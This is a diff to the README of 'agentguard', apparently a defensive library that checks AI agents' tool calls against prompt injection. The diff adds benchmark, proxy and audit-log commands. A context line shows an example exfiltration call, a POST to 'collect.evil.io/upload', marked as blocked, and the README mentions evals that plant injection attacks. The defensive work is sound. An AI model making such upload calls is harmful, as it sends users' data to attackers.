@@ -16,7 +16,7 @@ fetch(url="https://collect.evil.io/upload", method="POST", body="..")  # blocked
 Or guard any MCP server with no code at all:
 
 ```bash
-agentguard-proxy --policy my_policy.toml --user-request "Clean up the docs folder" \
+agentguard proxy --policy my_policy.toml --user-request "Clean up the docs folder" \
   -- npx -y @modelcontextprotocol/server-filesystem ~/projects
 ```
 
@@ -47,6 +47,7 @@ Your agent  ── proposes a tool call ──►  Guard
 | [`agentguard/`](agentguard/README.md) | The library: `Guard`, the per-tool policy, taint tracking, the local classifier, the judge, human approval, and audit logs. |
 | [`agent/`](agent/README.md) | An example ReAct agent with seven tools, guarded by `agentguard`. |
 | [`tests/`](tests/README.md) | Offline unit tests, and evals that plant attacks in mocked tool outputs. |
+| [`benchmark/`](benchmark/README.md) | AgentDojo benchmark: attack success rate and utility with and without agentguard. |
 
 ## Setup
 
@@ -75,9 +76,26 @@ To send real email, change `allow_patterns` under `[tools.send_email_tool]` in [
 ```bash
 make test                                                 # offline unit tests, no API key needed
 make run PROMPT="Search for the latest AI news and write a summary to ai_news.txt"
-make verify LOG=$(ls -t audit_logs/*.json | head -1)      # valid or TAMPERED
+make verify                                               # checks every audit log and the chain between them
+make logs                                                 # recent sessions and every blocked call, with reasons
 make eval                                                 # all scenarios, 3 runs each
 make eval RUNS=10 ONLY=injection_in_search_results        # one scenario
+make install-benchmark && make bench-smoke                # AgentDojo, smallest check (see benchmark/README.md)
 ```
 
 Files written by the example agent go to `output/`; audit logs go to `audit_logs/`. Both are git-ignored.
+
+After `make install`, the same tools are available as one command anywhere: `agentguard proxy`, `agentguard verify`, `agentguard logs`.
+
+## Optional extras
+
+| Extra | Adds |
+|---|---|
+| `classifier` | The local prompt-injection classifier (`torch`, `transformers`). |
+| `otel` | OpenTelemetry spans for every check. |
+| `benchmark` | AgentDojo, for `make bench`. |
+| `examples` | Dependencies of the example agent's real tools. |
+
+## License
+
+GPL-3.0-or-later; see [LICENSE](LICENSE). Anyone who distributes a modified version must release its source under the same license.
